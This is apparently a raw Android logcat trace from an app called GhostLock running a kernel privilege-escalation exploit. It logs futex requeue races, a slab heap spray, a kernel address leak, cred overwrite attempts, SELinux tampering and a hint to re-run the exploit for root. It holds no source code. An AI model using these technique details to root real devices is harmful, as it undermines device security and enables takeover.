+10-03 22:21:15.476  2650  2650 I GhostLock: PL| [*] consumer thread tid=13917 cpu=1 (target=1)
+10-03 22:21:15.476  2650  2650 I GhostLock: PL| [*] waiter thread tid=13915 cpu=0
+10-03 22:21:15.476  2650  2650 I GhostLock: PL| [*] owner thread tid=13916 cpu=0
+10-03 22:21:15.476  2650  2650 I GhostLock: PL| [*] waiter futex armed tid=13915 cpu=0 wait_sec=1
+10-03 22:21:15.476  2650  2650 I GhostLock: PL| [*] main requeue target waiter_tid=13915 self=2771 cpu=0
+10-03 22:21:15.476  2650  2650 I GhostLock: PL| [*] main requeue ret=-1 errno=35 (EDEADLK as upstream expects)
+10-03 22:21:15.476  2650  2650 I GhostLock: PL| [+]   [ckpt] enforce=0 -- write LANDED before the join
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] waiter futex done tid=13915 cpu=0 ret=-1 errno=11 sigusr1=5
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] mcast route enter walk#5 self=13915 cpu=0 waiter_tid=13915 page=ffffff80465f8000 lock=ffffff80465fa800 task=ffffff80465fac00 target=ffffff803e8a9990 value=ffffff8002b7cab8 off=96 attempts=1 probe=0
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] mcast shape=A tri=0 pc=ffffff803e8a9988 right=ffffff8002b7cab8 left=0000000000000000
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] mcast route seq=1 walk#5 lock=ffffff80465fa800 prev_ret=0 prev_errno=0 calls=0 success=0 self=13915 cpu=0
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] consumer seq=1 setattr done tid=13915 nice=1 ret=0 errno=0 self=13917 cpu=1 stamp_ret=-1 stamp_errno=99
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] mcast route won seq=1 walk#5 lock=ffffff80465fa800
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] mcast route done=1 calls=1 success=1 step=0 errno=0
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] owner holding f_pi_target, chained on f_pi_chain ret=0 errno=0 cpu=0
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*]   [ckpt] route_done step=0 err=0 calls=1 success=1
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] waited 12700ms for the cred pair (cred/real_cred now match)
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [!] SIGSYS: syscall 159 blocked by the seccomp filter; skipping it
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [!] SIGSYS: syscall 149 blocked by the seccomp filter; skipping it
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [-] payload could not normalise creds: uid=0 gid=1049270680
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [-] second write routed=1
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [-]   self uid=10089 euid=10089 (post-route)
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] W2: cred attempt 3/3
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] file channel: fds ready (req=4 out=5 state=6 live=7) in /data/user_de/0/io.github.ghostlock.dace/files
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] file channel: listener forked pid=13947
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [GLROOT] payload: doors open
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [-] restore agent: payload artefacts appeared -- restoring SELinux
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| gl: no live root channel in /data/user_de/0/io.github.ghostlock.dace/files -- the payload listener is not running (reboot, SIGKILL, or a chain that never completed)
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| gl: removed 8 stale artifact(s); re-run the exploit to get a working su
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [-] W2 uid probe: no answer within 3s (expected whenever the child already went into the payload) -- falling back to the store's own result
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] === W2: cred === target=0xffffff803e8a9998 mode=2 leaf=0
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] [T+34037ms]   heap spray start
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] [spray] geometry slab_order=2 slab=16384 objs_per_slab=16 frag=16384 send=20096 (pre/post=32 spray=272 prepare=256)
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] [spray] order-2 pool: held 1040 frag blocks across 40 pairs (presteal=1)
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] [spray] mm spray + kernelsnitch ready (cpu=4) +700ms
+10-03 22:21:15.477  2650  2650 I GhostLock: PL| [*] [spray] finding futex collisions... +1579ms
+10-03 22:21:15.478  2650  2650 I GhostLock: PL| [*] [spray] early collision screen 7/3 at 37%
+10-03 22:21:15.478  2650  2650 I GhostLock: PL| [*] [spray] futex collisions found +2763ms
+10-03 22:21:15.478  2650  2650 I GhostLock: PL| [*] [spray] mm_struct leaked=0xffffff8047a68c00 +2778ms
